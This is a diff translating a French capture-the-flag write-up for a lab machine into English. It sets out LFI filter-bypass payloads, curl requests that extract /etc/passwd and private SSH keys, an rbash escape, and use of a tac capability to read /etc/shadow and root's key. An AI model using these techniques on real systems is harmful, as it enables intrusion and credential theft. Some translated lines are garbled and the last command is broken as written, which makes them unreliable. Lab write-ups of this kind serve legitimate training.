@@ -36,21 +36,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2836).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2837).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.87 -oG allPorts
@@ -58,9 +58,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.87 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2838).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap 22,80:**
+**Port Version Scan with Nmap 22,80:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.10.87 -oN targeted 
@@ -68,19 +68,19 @@ nmap -sCV -p22,80 10.10.10.87 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2839).png" alt=""><figcaption></figcaption></figure>
 
-## Exploitation du Port 80
+## Port 80 Exploitation
 
 <figure><img src="../../../.gitbook/assets/image (2840).png" alt=""><figcaption></figcaption></figure>
 
 #### Interception avec BurpSuite
 
-Nous analysons les requêtes et identifions une vulnérabilité **LFI** (Local File Inclusion).
+We analyze queries and identify a vulnerability **LFI** (Local File Inclusion).
 
 <figure><img src="../../../.gitbook/assets/image (2841).png" alt=""><figcaption></figcaption></figure>
 
 ### Test LFI basique
 
-Nous essayons d’accéder à `/etc/passwd` :
+We try to access `/etc/passwd`:
 
 ```
 ../../../../etc/passwd
@@ -92,19 +92,19 @@ Cela ne fonctionne pas.
 
 ### Contournement du filtre LFI
 
-Nous testons un contournement avec
+We are testing a bypass with
 
 ```
 ....//....//../....//..//....//etc/passwd
 ```
 
-Ce contournement fonctionne, et nous pouvons maintenant lister le fichier `/etc/passwd`.
+This bypass works, and we can now list the `/etc/passwd` file.
 
 <figure><img src="../../../.gitbook/assets/image (2843).png" alt=""><figcaption></figcaption></figure>
 
-#### Extraction du fichier avec Curl
+#### File extraction with Curl
 
-Nous utilisons `curl` pour récupérer le fichier via l'endpoint vulnérable :
+We use `curl` to recover the file via the vulnerable endpoint:
 
 {% code overflow="wrap" %}
 ```bash
@@ -112,17 +112,17 @@ curl -s -X POST http://10.10.10.87/fileRead.php -d "file=....//....//../....//..
 ```
 {% endcode %}
 
-Nous trouvons l’utilisateur **nobody**.
+We find the user **nobody**.
 
 <figure><img src="../../../.gitbook/assets/image (2844).png" alt=""><figcaption></figcaption></figure>
 
-### Accès au répertoire `.ssh` de nobody
+### Access to the `.ssh` directory of nobody
 
-Nous interceptons la requête de la page `list.html` et constatons que la variable `path` est utilisée pour récupérer les fichiers.
+We intercept the request from the `list.html` page and note that the `path` variable is used to recover files.
 
 <figure><img src="../../../.gitbook/assets/image (2845).png" alt=""><figcaption></figcaption></figure>
 
-Nous explorons le répertoire home de `nobody` :
+We explore the home directory of `nobody`:
 
 ```
 ....//....//../....//..//....//home/nobody/.ssh/
@@ -130,9 +130,9 @@ Nous explorons le répertoire home de `nobody` :
 
 <figure><img src="../../../.gitbook/assets/image (2846).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons un fichier `.monitor`.
+We find a `.monitor` file.
 
-#### Extraction de la clé privée SSH
+#### Extraction of SSH private key
 
 {% code overflow="wrap" %}
 ```bash
@@ -140,13 +140,13 @@ curl -s -X POST http://10.10.10.87/fileRead.php -d "file=....//....//../....//..
 ```
 {% endcode %}
 
-Nous récupérons une clé privée.
+We're picking up a private key.
 
 <figure><img src="../../../.gitbook/assets/image (2847).png" alt=""><figcaption></figcaption></figure>
 
-#### Connexion SSH à nobody
+#### SSH connection to nobody
 
-Nous nous connectons avec la clé récupérée :
+We connect with the recovered key:
 
 ```bash
 ssh nobody@10.10.10.87 -i id_rsa
@@ -160,27 +160,27 @@ ssh nobody@10.10.10.87 -i id_rsa
 
 ## Pivoting User operator
 
-Nous identifions un utilisateur `operator`
+We identify a user `operator`
 
 <figure><img src="../../../.gitbook/assets/image (2850).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons un fichier `authorized_keys` appartenant à `monitor`.
+We find a `authorized_keys` file belonging to `monitor`.
 
 <figure><img src="../../../.gitbook/assets/image (2851).png" alt=""><figcaption></figcaption></figure>
 
-#### Connexion SSH à monitor
+#### SSH connection to monitor
 
 ```bash
 ssh monitor@127.0.0.1 -i .monitor
 ```
 
-Nous nous retrouvons dans un shell restreint (`rbash`).
+We find ourselves in a small shell (`rbash`).
 
 <figure><img src="../../../.gitbook/assets/image (2852).png" alt=""><figcaption></figcaption></figure>
 
 ### Contournement du shell restreint
 
-Nous lançons une session SSH en spécifiant `bash` :
+We start a SSH session by specifying `bash`:
 
 ```bash
 ssh monitor@127.0.0.1 -i .monitor "bash --noprofile"
@@ -192,19 +192,19 @@ ssh monitor@127.0.0.1 -i .monitor "bash --noprofile"
 
 ### Capabilities- Tac
 
-Nous listons les fichiers avec des capacités spécifiques :
+We list files with specific capabilities:
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Nous identifions que **tac** dispose de la capacité `cap_dac_read_search+ei` :
+We identify that **tac** has the `cap_dac_read_search+ei` capability:
 
 <figure><img src="../../../.gitbook/assets/image (2854).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploitation de tac pour lire les fichiers protégés
+#### Tap operation to read protected files
 
-La commande `tac` (inverse de `cat`) nous permet de lire les fichiers en inversant leur contenu.
+The `tac` command (inverse of `cat`) allows us to play the files by inverting their content.
 
 ```bash
 tac /etc/shadow
@@ -222,7 +222,7 @@ tac /root/root.txt | tac
 
 <figure><img src="../../../.gitbook/assets/image (2857).png" alt="" width="545"><figcaption></figcaption></figure>
 
-**Récupération de la clé SSH root**
+**Recovery of SSH root key**
 
 ```bash
 /usr/bin/tac | /root/.ssh/id_rsa | /usr/bin/tac
